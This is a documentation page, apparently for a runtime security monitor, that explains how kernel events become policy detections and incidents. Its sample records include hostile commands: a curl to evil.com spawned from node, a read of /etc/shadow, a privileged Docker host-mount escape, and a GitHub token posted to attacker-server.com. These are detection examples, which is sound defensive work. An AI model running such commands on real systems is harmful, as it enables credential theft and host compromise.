@@ -1,0 +1,559 @@
+---
+title: 'Events, Detections & Incidents'
+description: 'Understanding Garnet mental model for runtime security'
+---
+
+## The Core Mental Model
+
+Garnet transforms raw system activity into actionable security insights through three distinct stages:
+
+```
+Event → Detection → Incident
+```
+
+Understanding this flow is critical to using Garnet effectively.
+
+## Events
+
+**Definition**: Raw eBPF signal captured from the kernel
+
+Events are the foundation of Garnet's runtime monitoring. Every system call that matches our monitoring criteria generates an event.
+
+### Event Types
+
+<Tabs>
+  <Tab title="Process Events">
+    **What**: Process creation, execution, and termination
+
+    **Examples**:
+    ```json
+    {
+      "type": "process.exec",
+      "process": {
+        "name": "/usr/bin/node",
+        "args": ["node", "scripts/postinstall.js"],
+        "pid": 12345,
+        "parent_pid": 12340,
+        "user": "runner"
+      },
+      "timestamp": "2025-10-23T10:47:32Z"
+    }
+    ```
+
+    **Common patterns**:
+    - `execve()` - Execute a new program
+    - `fork()` / `clone()` - Create child process
+    - Shell spawns (`/bin/sh`, `/bin/bash`)
+    - Interpreter execution (node, python, ruby)
+  </Tab>
+
+  <Tab title="Network Events">
+    **What**: Network connections and DNS queries
+
+    **Examples**:
+    ```json
+    {
+      "type": "network.connect",
+      "network": {
+        "destination": "pool.xmrig.com:3333",
+        "protocol": "tcp",
+        "local_port": 54321
+      },
+      "process": {
+        "name": "/usr/bin/curl",
+        "pid": 12350
+      },
+      "timestamp": "2025-10-23T10:47:48Z"
+    }
+    ```
+
+    **Common patterns**:
+    - DNS queries
+    - TCP/UDP connections
+    - HTTP/HTTPS requests
+    - Unexpected outbound traffic
+  </Tab>
+
+  <Tab title="File Events">
+    **What**: File system operations
+
+    **Examples**:
+    ```json
+    {
+      "type": "file.open",
+      "file": {
+        "path": "/etc/shadow",
+        "mode": "read",
+        "flags": "O_RDONLY"
+      },
+      "process": {
+        "name": "/usr/bin/cat",
+        "pid": 12355
+      },
+      "timestamp": "2025-10-23T10:48:00Z"
+    }
+    ```
+
+    **Common patterns**:
+    - Sensitive file access (`/etc/shadow`, `~/.ssh/`)
+    - Permission changes (`chmod`)
+    - Directory traversal
+    - Unexpected writes
+  </Tab>
+
+  <Tab title="Container Events">
+    **What**: Container-specific activity
+
+    **Examples**:
+    ```json
+    {
+      "type": "container.runtime_modify",
+      "container": {
+        "id": "abc123",
+        "image": "node:18-alpine",
+        "namespace": "production"
+      },
+      "action": "exec_into_container",
+      "timestamp": "2025-10-23T10:48:15Z"
+    }
+    ```
+
+    **Common patterns**:
+    - Image pulls
+    - Runtime modifications
+    - Escape attempts
+    - Privileged operations
+  </Tab>
+</Tabs>
+
+### Event Enrichment
+
+Every event is enriched with context before analysis:
+
+| Context Type | Information Added |
+|--------------|-------------------|
+| **Process Tree** | Full parent-child relationships |
+| **Kubernetes** | Namespace, pod, deployment, labels |
+| **CI/CD** | Repository, workflow, commit, branch |
+| **User** | UID, username, groups |
+| **Geo** | Network destination country/ASN |
+
+**Example enriched event**:
+```json
+{
+  "type": "network.connect",
+  "destination": "185.220.101.1:443",
+  "process_tree": [
+    "/usr/bin/npm install",
+    "/usr/bin/node npm/lib/install.js",
+    "/usr/bin/node node_modules/malicious/index.js",
+    "/usr/bin/curl 185.220.101.1"
+  ],
+  "context": {
+    "k8s": {
+      "namespace": "ci-runners",
+      "pod": "runner-abc123"
+    },
+    "workflow": {
+      "repo": "org/app",
+      "workflow": "build.yml",
+      "commit": "a1b2c3d"
+    },
+    "geo": {
+      "country": "RU",
+      "asn": "AS12345 - Suspicious Hosting"
+    }
+  }
+}
+```
+
+## Detections
+
+**Definition**: Event that matches a policy rule
+
+When an event matches a policy, it becomes a **detection**. Not all events are detections—only those that match your configured rules.
+
+### Detection Flow
+
+```mermaid
+graph LR
+    A[Event] --> B{Matches Policy?}
+    B -->|No| C[Discarded]
+    B -->|Yes| D[Detection]
+    D --> E{Action}
+    E -->|monitor| F[Logged]
+    E -->|alert| G[Incident]
+    E -->|block| H[Blocked + Incident]
+```
+
+### Detection Example
+
+**Policy**:
+```hcl
+policy "Interpreter Shell Spawn" {
+  type = "process"
+  match = exec_from_interpreter()
+  action = "block"
+  scope = "workflow"
+}
+```
+
+**Event** (raw):
+```
+process.exec: /usr/bin/node → /bin/sh -c "curl http://evil.com"
+```
+
+**Detection** (after policy match):
+```json
+{
+  "detection_id": "det_abc123",
+  "policy": {
+    "name": "Interpreter Shell Spawn",
+    "matched_rule": "exec_from_interpreter()",
+    "action": "block"
+  },
+  "event": {
+    "type": "process.exec",
+    "process": "/bin/sh",
+    "parent": "/usr/bin/node",
+    "args": ["-c", "curl http://evil.com"]
+  },
+  "context": {...},
+  "timestamp": "2025-10-23T10:47:32Z"
+}
+```
+
+### Detection Fields
+
+Every detection includes:
+
+<AccordionGroup>
+  <Accordion title="Policy Match Details">
+    - Policy name and ID
+    - Matched rule expression
+    - Configured action (monitor/alert/block)
+    - Severity level (info/low/medium/high/critical)
+  </Accordion>
+
+  <Accordion title="Event Data">
+    - Original event type
+    - Process, network, or file details
+    - Full process tree
+    - Enriched context
+  </Accordion>
+
+  <Accordion title="Action Taken">
+    - Was it blocked?
+    - Response time (TTD, TTR)
+    - Automatic or manual action
+    - Notification recipients
+  </Accordion>
+</AccordionGroup>
+
+## Incidents
+
+**Definition**: Detection requiring action or blocked automatically
+
+Incidents are the security events you actually care about. They're created when:
+- A detection with `action = "alert"` fires
+- A detection with `action = "block"` fires and blocks the action
+- Multiple related detections are clustered together
+
+### Incident Lifecycle
+
+```
+New → Investigating → Resolved → Closed
+             ↓
+         Escalated
+```
+
+### Incident Anatomy
+
+<CodeGroup>
+
+```json Full Incident
+{
+  "incident_id": "inc_xyz789",
+  "status": "blocked_automatically",
+  "severity": "high",
+
+  "summary": {
+    "title": "Malicious npm package attempted C2 connection",
+    "description": "Node.js process spawned unexpected shell and attempted outbound connection to known cryptomining pool",
+    "ttd_seconds": 47,
+    "ttr_seconds": 0
+  },
+
+  "detections": [
+    {
+      "detection_id": "det_001",
+      "policy": "Interpreter Shell Spawn",
+      "action_taken": "blocked",
+      "timestamp": "2025-10-23T10:47:32Z"
+    },
+    {
+      "detection_id": "det_002",
+      "policy": "DropDomain",
+      "action_taken": "blocked",
+      "timestamp": "2025-10-23T10:47:48Z"
+    }
+  ],
+
+  "timeline": [
+    {
+      "time": "00:00",
+      "event": "npm install started"
+    },
+    {
+      "time": "00:12",
+      "event": "Package postinstall script executed"
+    },
+    {
+      "time": "00:47",
+      "event": "Shell spawn detected → BLOCKED",
+      "detection_id": "det_001"
+    },
+    {
+      "time": "00:48",
+      "event": "C2 connection attempt → BLOCKED",
+      "detection_id": "det_002"
+    },
+    {
+      "time": "01:02",
+      "event": "Incident created and team notified"
+    }
+  ],
+
+  "context": {
+    "scope": "workflow",
+    "repository": "org/frontend-app",
+    "workflow": "npm-install-test.yml",
+    "triggered_by": "pull_request #123"
+  },
+
+  "share_url": "https://garnet.ai/p/xyz789",
+  "packet_url": "https://app.garnet.ai/api/incidents/xyz789/packet"
+}
+```
+
+```json AI Insights
+{
+  "incident_id": "inc_xyz789",
+
+  "ai_insights": {
+    "severity_score": 8.5,
+    "confidence": 0.92,
+
+    "summary": "Detected supply chain attack via malicious npm package. Package 'left-pad-crypto' (v2.1.0) executed hidden cryptocurrency miner during postinstall phase.",
+
+    "impact_analysis": {
+      "affected_systems": 1,
+      "potential_damage": "Resource consumption, credential theft",
+      "blast_radius": "Single workflow run (isolated)"
+    },
+
+    "recommended_actions": [
+      {
+        "priority": 1,
+        "action": "Remove 'left-pad-crypto' from package.json",
+        "reason": "Confirmed malicious behavior"
+      },
+      {
+        "priority": 2,
+        "action": "Audit recent workflow runs for similar patterns",
+        "command": "garnet search --policy 'Interpreter Shell Spawn' --last 7d"
+      },
+      {
+        "priority": 3,
+        "action": "Enable strict policy for all CI workflows",
+        "command": "garnet policy apply ci-strict --scope workflow:*"
+      }
+    ],
+
+    "related_threats": [
+      {
+        "cve": "N/A (zero-day)",
+        "package": "left-pad-crypto",
+        "first_seen": "2025-10-20",
+        "threat_intel": "Reported by 47 other Garnet users"
+      }
+    ]
+  }
+}
+```
+
+</CodeGroup>
+
+### Incident Metrics
+
+Garnet tracks two key metrics for every incident:
+
+#### Time to Detect (TTD)
+
+**Definition**: Time from malicious action start to detection creation
+
+```
+TTD = Detection Timestamp - Event Timestamp
+```
+
+**Example**:
+- Package starts mining: `10:47:00`
+- Garnet detects pattern: `10:47:47`
+- **TTD = 47 seconds**
+
+**Good TTD**: < 60 seconds (industry average: 200+ days!)
+
+#### Time to Respond (TTR)
+
+**Definition**: Time from detection to action taken
+
+```
+TTR = Response Timestamp - Detection Timestamp
+```
+
+**Example**:
+- Detection created: `10:47:47`
+- Action blocked: `10:47:47` (automatic)
+- **TTR = 0 seconds** (auto-block)
+
+For manual response:
+- Detection created: `10:47:47`
+- Engineer investigates: `11:15:30`
+- **TTR = 27 minutes 43 seconds**
+
+**Good TTR**: 0 seconds (auto-block) or < 15 minutes (manual)
+
+### Incident Severity
+
+| Level | Description | Example |
+|-------|-------------|---------|
+| **Critical** | Active exploitation, data exfiltration | Credentials sent to attacker C2 |
+| **High** | Malicious behavior blocked | Cryptominer blocked |
+| **Medium** | Suspicious but not confirmed malicious | Unexpected network connection |
+| **Low** | Policy deviation, likely benign | New package added without review |
+| **Info** | Informational, no action needed | Baseline update notification |
+
+Severity is determined by:
+1. **Policy configuration** (manual severity)
+2. **AI analysis** (behavioral scoring)
+3. **Context** (scope, user, environment)
+
+## Event → Detection → Incident Examples
+
+### Example 1: npm Worm
+
+**Event** (raw):
+```
+process.exec: /usr/bin/node node_modules/malicious/index.js
+process.fork: /bin/sh -c curl http://pool.xmrig.com
+network.dns: pool.xmrig.com → 185.220.101.1
+network.connect: 185.220.101.1:3333
+```
+
+**Detections**:
+1. Policy "Interpreter Shell Spawn" matched shell spawn from Node
+2. Policy "DropDomain" matched connection to `pool.xmrig.com`
+
+**Incident**:
+- **Title**: npm package attempted cryptomining
+- **Severity**: High
+- **Status**: Blocked automatically
+- **TTD**: 47s, **TTR**: 0s
+
+### Example 2: Kubernetes Escape Attempt
+
+**Event** (raw):
+```
+file.open: /var/run/docker.sock (from container)
+process.exec: docker run --privileged -v /:/host
+```
+
+**Detections**:
+1. Policy "Container Escape" matched Docker socket access
+2. Policy "Privileged Container Spawn" matched `--privileged` flag
+
+**Incident**:
+- **Title**: Container attempted host escape
+- **Severity**: Critical
+- **Status**: Blocked + escalated
+- **TTD**: 2s, **TTR**: 0s
+
+### Example 3: CI Credential Theft
+
+**Event** (raw):
+```
+file.open: /home/runner/.github/token
+network.connect: attacker-server.com:443
+network.http: POST /exfil (with token in body)
+```
+
+**Detections**:
+1. Policy "Sensitive File Access" matched GitHub token read
+2. Policy "Data Exfiltration" matched outbound POST with secret
+
+**Incident**:
+- **Title**: GitHub token exfiltration attempt
+- **Severity**: Critical
+- **Status**: Blocked + tokens rotated
+- **TTD**: 15s, **TTR**: 0s (auto-block) + 3m (token rotation)
+
+## Viewing in the Dashboard
+
+### Events View
+
+```
+https://app.garnet.ai/events
+```
+
+Shows real-time feed of all events (useful for debugging and baseline building).
+
+**Filters**:
+- Event type (process, network, file)
+- Time range
+- Scope (workflow, cluster, etc.)
+- Process name, network destination
+
+### Detections View
+
+```
+https://app.garnet.ai/detections
+```
+
+Shows all policy matches (includes both incidents and monitor-only detections).
+
+**Filters**:
+- Policy name
+- Action (monitor, alert, block)
+- Severity
+- Has incident? (yes/no)
+
+### Incidents View
+
+```
+https://app.garnet.ai/incidents
+```
+
+Shows actionable security events requiring review or already blocked.
+
+**Filters**:
+- Status (new, investigating, resolved)
+- Severity
+- Scope
+- Date range
+
+## Next Steps
+
+<CardGroup cols={2}>
+  <Card title="Policies & Actions" icon="list-check" href="/concepts/policies-and-actions">
+    Learn how to define detection rules
+  </Card>
+  <Card title="Scopes & Context" icon="layer-group" href="/concepts/scopes-and-context">
+    Apply policies to specific environments
+  </Card>
+  <Card title="Metrics (TTD/TTR)" icon="chart-line" href="/concepts/metrics-ttd-ttr">
+    Measure security program effectiveness
+  </Card>
+  <Card title="Run a Fire Drill" icon="fire" href="/fire-drills/npm-worm-ci">
+    See events→detections→incidents in action
+  </Card>
+</CardGroup>
